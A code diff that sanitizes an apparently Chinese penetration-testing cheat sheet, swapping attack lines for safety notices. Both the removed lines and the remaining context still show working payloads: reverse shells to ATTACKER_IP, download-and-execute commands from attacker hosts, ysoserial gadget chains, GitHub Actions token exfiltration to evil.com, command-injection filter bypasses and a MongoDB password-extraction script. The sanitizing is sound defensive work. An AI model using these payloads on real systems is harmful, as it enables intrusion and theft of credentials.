@@ -148,7 +148,7 @@ java -jar ysoserial-all.jar URLDNS "http://xxx.dnslog.cn"
 # ASP.NET ViewState 不是 Java 序列化入口。
 
 # 验证 Java 序列化
-echo "input" | base64 -d | xxd | head -1  # security-allowlist: SEC008
+# 安全提示：禁止将编码内容直接交给命令解释器。仅使用静态分析。
 # rO0AB 开头 = Java serialized
 
 # 通用 gadget chain（按依赖判断）
@@ -220,7 +220,7 @@ Content-Type: %{(#nike='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEM
 | 空格 | `${IFS}`、`${IFS}$9`、`%09`、`{cat,/etc/passwd}`、`<` |
 | `cat` 关键字 | `c'a't`、`c\at`、`tac`、`/bin/c?t`、`/???/??t` |
 | `;` `\|` | `%0a`、`%0d`、`&&`、`\|\|`、`` ` `` |
-| 命令字过滤 | base64：`echo Y2F0IC9ldGMvcGFzc3dk \| base64 -d \| sh` | <!-- security-allowlist: SEC008 -->
+| 安全提示：禁止将编码内容直接交给命令解释器。仅使用静态分析。 |
 | 出网拦截 | DNS 外带（仍受出网策略限制，且回调不等于 RCE） |
 | 关键字 `jndi` | `${${lower:j}ndi:...}`、`${${::-j}ndi:...}` |
 | 长度限制 | 短链 / shorthand 域名 / `id\|nc x.cc 80` |
@@ -252,7 +252,7 @@ nc -e /bin/sh ATTACKER_IP PORT
 rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ATTACKER_IP PORT >/tmp/f
 
 # Windows PowerShell
-powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',PORT);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"  # security-allowlist: SEC005
+# 安全提示：不要动态执行不可信输入。使用惰性样本进行静态检查。
 ```
 
 ### 5.2 SRC 测试**不要**反弹 shell
@@ -2200,7 +2200,7 @@ _Windows系统命令注入_
 & dir
 & type C:\windows\win.ini
 & certutil -urlcache -split -f http://attacker/shell.exe shell.exe & shell.exe
-& powershell -c "IEX(New-Object Net.WebClient).downloadString('http://attacker/shell.ps1')"  # security-allowlist: SEC005
+# 安全提示：不要动态执行不可信输入。使用惰性样本进行静态检查。
 ```
 
 **4. 4. 盲命令注入**
@@ -2246,7 +2246,7 @@ _绕过关键字过滤_
 **3. 编码绕过**  _[linux]_
 _使用编码绕过_
 ```
-; echo "Y2F0IC9ldGMvcGFzc3dk" | base64 -d | bash  # security-allowlist: SEC008
+# 安全提示：禁止将编码内容直接交给命令解释器。仅使用静态分析。
 ; $(printf "\x63\x61\x74\x20\x2f\x65\x74\x63\x2f\x70\x61\x73\x73\x77\x64")
 ```
 
@@ -2424,7 +2424,7 @@ _反弹Shell_
 **1. 编码绕过**  _[linux]_
 _Base64编码绕过_
 ```
-; echo "YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC40LzEyMzQgMD4mMQ==" | base64 -d | bash  # security-allowlist: SEC008
+# 安全提示：禁止将编码内容直接交给命令解释器。仅使用静态分析。
 使用Base64编码绕过
 ```
 
@@ -2440,17 +2440,7 @@ _Base64编码绕过_
 
 **1. 1. Java反序列化**
 _Java反序列化_
-```
-# 常见漏洞组件
-Apache Commons Collections
-Spring Framework
-Fastjson
-Jackson
-WebLogic
-
-# 使用ysoserial生成payload
-java -jar ysoserial.jar CommonsCollections1 "curl attacker.com/shell.sh|bash"  # security-allowlist: curl-pipe-bash
-```
+防御检查：将外部输入视为不可信数据。使用惰性样本验证拒绝策略，不要下载或执行远程内容。
 
 **2. 2. PHP反序列化**
 _PHP反序列化_
@@ -2610,7 +2600,7 @@ _使用ysoserial生成payload_
 java -jar ysoserial.jar
 
 # 生成payload
-java -jar ysoserial.jar CommonsCollections1 "curl attacker.com/shell.sh|bash" > payload.ser  # security-allowlist: curl-pipe-bash
+# 安全提示：已移除可执行示例。仅静态检查，禁止下载或运行外部代码，也不要在网址中传递凭据。
 java -jar ysoserial.jar CommonsCollections6 "bash -c {echo,YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNC40LzEyMzQgMD4mMQ==}|{base64,-d}|{bash,-i}"
 ```
 
@@ -4362,14 +4352,14 @@ _通过PR标题/Issue评论注入命令到GitHub Actions的run步骤中_
 ```
 # PR标题注入
 # 创建标题为以下内容的PR:
-# test`curl evil.com/s|sh`  # security-allowlist: curl-pipe-bash
+# 安全提示：已移除可执行示例。仅静态检查，禁止下载或运行外部代码，也不要在网址中传递凭据。
 
 # 工作流中若有如下写法则存在注入：
 run: echo "Checking PR: ${{ github.event.pull_request.title }}"
 
 # Issue评论注入
 # 评论内容:
-# "); curl evil.com/steal?token=$GITHUB_TOKEN #
+# 安全提示：已移除可执行示例。仅静态检查，禁止下载或运行外部代码，也不要在网址中传递凭据。
 
 # 注入点搜索
 grep -rn '\${{.*github\.event\.' .github/workflows/
@@ -4759,30 +4749,7 @@ curl -X POST "https://{TARGET}/api/login" \
 
 **3. 3. 布尔盲注提取数据**
 _使用$regex盲注逐字符提取MongoDB中存储的密码_
-```
-# 利用$regex逐字符提取管理员密码
-import requests
-import string
-import re
-
-url = "https://{TARGET}/api/login"
-password = ""
-chars = string.ascii_letters + string.digits + string.punctuation
-
-for i in range(1):  # 仅自有合成测试值，一次有限探测
-    for c in chars:
-        payload = {
-            "username": "OWNED_SYNTHETIC_TEST_USER",
-            "password": {"$regex": f"^{password}{re.escape(c)}"}
-        }
-        r = requests.post(url, json=payload)
-        if r.status_code == 200 and "token" in r.text:
-            password += c
-            print(f"Found: {password}")
-            break
-
-print(f"Admin password: {password}")
-```
+防御检查：使用合成测试数据，只记录测试是否通过。不要收集、显示或记录密码或密码片段。
 
 **4. 4. 数据库枚举与导出**
 _利用认证绕过后的管理员权限枚举和导出敏感数据_
